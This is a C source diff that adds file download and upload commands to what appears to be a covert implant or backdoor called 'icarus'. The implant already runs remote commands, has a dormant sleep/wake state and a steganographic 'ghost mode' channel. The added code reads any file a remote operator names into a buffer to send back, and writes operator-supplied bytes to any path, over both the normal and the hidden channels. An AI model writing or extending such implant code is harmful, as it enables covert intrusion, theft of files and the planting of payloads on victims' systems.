@@ -111,6 +111,9 @@ typedef struct {
 #define VERB_CMD_POLL   'P'   /* poll for output */
 #define VERB_CMD_SLEEP  'S'
 #define VERB_CMD_WAKE   'W'
+#define VERB_CMD_DOWNLOAD 'D'
+#define VERB_CMD_UPLOAD   'U'
+#define VERB_CMD_UPLOAD_END 'X'
 
 #define VERB_RPL_ACK    0x80  /* acknowledged */
 #define VERB_RPL_DATA   0x81  /* output chunk, more follows */
@@ -149,6 +152,11 @@ static int           g_cmdlen;
 static unsigned char g_outbuf[OUTBUF_MAX];
 static int           g_outlen;
 static int           g_outpos;
+
+/* File transfer state */
+static int  g_upload_mode;
+static int  g_upload_size;
+static char g_filepath[256];
 
 /* Ghost mode state */
 static uint16_t g_stego_id;
@@ -815,8 +823,13 @@ static int handle_fast(const unsigned char *cmd, int cmd_len, int debug,
         return build_reply(reply, VERB_RPL_ACK, NULL, 0);
     case VERB_CMD_CHUNK:
         if (g_dormant) return build_reply(reply, VERB_RPL_IDLE, NULL, 0);
-        if (g_cmdlen + dlen < CMDBUF_MAX)
-            { memcpy(g_cmdbuf + g_cmdlen, data, dlen); g_cmdlen += dlen; }
+        if (g_upload_mode) {
+            if (g_outlen + dlen <= OUTBUF_MAX)
+                { memcpy(g_outbuf + g_outlen, data, dlen); g_outlen += dlen; }
+        } else {
+            if (g_cmdlen + dlen < CMDBUF_MAX)
+                { memcpy(g_cmdbuf + g_cmdlen, data, dlen); g_cmdlen += dlen; }
+        }
         return build_reply(reply, VERB_RPL_ACK, NULL, 0);
     case VERB_CMD_RUN:
         if (g_dormant) return build_reply(reply, VERB_RPL_IDLE, NULL, 0);
@@ -836,6 +849,45 @@ static int handle_fast(const unsigned char *cmd, int cmd_len, int debug,
                                    g_outbuf + g_outpos, chunk);
             g_outpos += chunk;
             return rlen;
+        }
+    case VERB_CMD_DOWNLOAD:
+        if (g_dormant || g_cmdlen == 0)
+            return build_reply(reply, VERB_RPL_ERR, NULL, 0);
+        g_cmdbuf[g_cmdlen] = '\0';
+        g_outlen = 0; g_outpos = 0;
+        {
+            FILE *fp = fopen(g_cmdbuf, "rb");
+            if (fp) { g_outlen = (int)fread(g_outbuf, 1, OUTBUF_MAX, fp); fclose(fp); }
+        }
+        if (debug) fprintf(stderr, "[icarus] download: %s (%d bytes)\n", g_cmdbuf, g_outlen);
+        g_cmdlen = 0;
+        return build_reply(reply, VERB_RPL_ACK, NULL, 0);
+    case VERB_CMD_UPLOAD:
+        if (g_dormant || g_cmdlen == 0)
+            return build_reply(reply, VERB_RPL_ERR, NULL, 0);
+        g_cmdbuf[g_cmdlen] = '\0';
+        strncpy(g_filepath, g_cmdbuf, sizeof(g_filepath) - 1);
+        g_filepath[sizeof(g_filepath) - 1] = '\0';
+        g_cmdlen = 0;
+        g_upload_size = (dlen >= 2) ? (int)(data[0] | (data[1] << 8)) : 0;
+        if (g_upload_size > OUTBUF_MAX) g_upload_size = OUTBUF_MAX;
+        g_outlen = 0; g_outpos = 0;
+        g_upload_mode = 1;
+        if (debug) fprintf(stderr, "[icarus] upload start: %s (%d bytes)\n", g_filepath, g_upload_size);
+        return build_reply(reply, VERB_RPL_ACK, NULL, 0);
+    case VERB_CMD_UPLOAD_END:
+        if (!g_upload_mode)
+            return build_reply(reply, VERB_RPL_ERR, NULL, 0);
+        {
+            int wlen = (g_upload_size > 0 && g_upload_size <= g_outlen) ? g_upload_size : g_outlen;
+            FILE *fp = fopen(g_filepath, "wb");
+            int ok = 0;
+            if (fp) { ok = ((int)fwrite(g_outbuf, 1, wlen, fp) == wlen); fclose(fp); }
+            if (debug) fprintf(stderr, "[icarus] upload end: %s (%d bytes, %s)\n",
+                               g_filepath, wlen, ok ? "ok" : "fail");
+            g_upload_mode = 0; g_upload_size = 0;
+            g_filepath[0] = '\0'; g_outlen = 0;
+            return build_reply(reply, ok ? VERB_RPL_ACK : VERB_RPL_ERR, NULL, 0);
         }
     default:
         return 0;
@@ -927,9 +979,14 @@ static void handle_ghost(int frame_type, const unsigned char *data, int debug) {
     switch (frame_type) {
     case STEGO_FT_DATA:
         if (g_dormant) return;
-        if (g_cmdlen + STEGO_DATA_PER_PKT < CMDBUF_MAX)
-            { memcpy(g_cmdbuf + g_cmdlen, data, STEGO_DATA_PER_PKT); g_cmdlen += STEGO_DATA_PER_PKT; }
-        if (debug) fprintf(stderr, "[icarus] ghost chunk +%d\n", STEGO_DATA_PER_PKT);
+        if (g_upload_mode) {
+            if (g_outlen + STEGO_DATA_PER_PKT <= OUTBUF_MAX)
+                { memcpy(g_outbuf + g_outlen, data, STEGO_DATA_PER_PKT); g_outlen += STEGO_DATA_PER_PKT; }
+        } else {
+            if (g_cmdlen + STEGO_DATA_PER_PKT < CMDBUF_MAX)
+                { memcpy(g_cmdbuf + g_cmdlen, data, STEGO_DATA_PER_PKT); g_cmdlen += STEGO_DATA_PER_PKT; }
+        }
+        if (debug) fprintf(stderr, "[icarus] ghost chunk +%d%s\n", STEGO_DATA_PER_PKT, g_upload_mode?" (upload)":"");
         break;
     case STEGO_FT_CMD:
         switch (data[0]) {
@@ -947,6 +1004,39 @@ static void handle_ghost(int frame_type, const unsigned char *data, int debug) {
         case 'W':
             g_dormant = 0;
             if (debug) fprintf(stderr, "[icarus] ghost wake\n");
+            break;
+        case 'D':
+            if (g_dormant || g_cmdlen == 0) break;
+            while (g_cmdlen > 0 && g_cmdbuf[g_cmdlen - 1] == '\0') g_cmdlen--;
+            g_cmdbuf[g_cmdlen] = '\0';
+            g_outlen = 0; g_outpos = 0;
+            { FILE *fp = fopen(g_cmdbuf, "rb");
+              if (fp) { g_outlen = (int)fread(g_outbuf, 1, OUTBUF_MAX, fp); fclose(fp); } }
+            if (debug) fprintf(stderr, "[icarus] ghost download: %s (%d bytes)\n", g_cmdbuf, g_outlen);
+            g_cmdlen = 0;
+            g_stego_sending = 1; g_stego_seq = 0;
+            break;
+        case 'U':
+            if (g_dormant || g_cmdlen == 0) break;
+            while (g_cmdlen > 0 && g_cmdbuf[g_cmdlen - 1] == '\0') g_cmdlen--;
+            g_cmdbuf[g_cmdlen] = '\0';
+            strncpy(g_filepath, g_cmdbuf, sizeof(g_filepath) - 1);
+            g_filepath[sizeof(g_filepath) - 1] = '\0';
+            g_cmdlen = 0;
+            g_upload_size = (int)(data[1] | (data[2] << 8));
+            if (g_upload_size > OUTBUF_MAX) g_upload_size = OUTBUF_MAX;
+            g_outlen = 0; g_outpos = 0;
+            g_upload_mode = 1;
+            if (debug) fprintf(stderr, "[icarus] ghost upload start: %s (%d bytes)\n", g_filepath, g_upload_size);
+            break;
+        case 'X':
+            if (!g_upload_mode) break;
+            { int wlen = (g_upload_size > 0 && g_upload_size <= g_outlen) ? g_upload_size : g_outlen;
+              FILE *fp = fopen(g_filepath, "wb");
+              if (fp) { fwrite(g_outbuf, 1, wlen, fp); fclose(fp); }
+              if (debug) fprintf(stderr, "[icarus] ghost upload end: %s (%d bytes)\n", g_filepath, wlen); }
+            g_upload_mode = 0; g_upload_size = 0;
+            g_filepath[0] = '\0'; g_outlen = 0;
             break;
         }
         break;
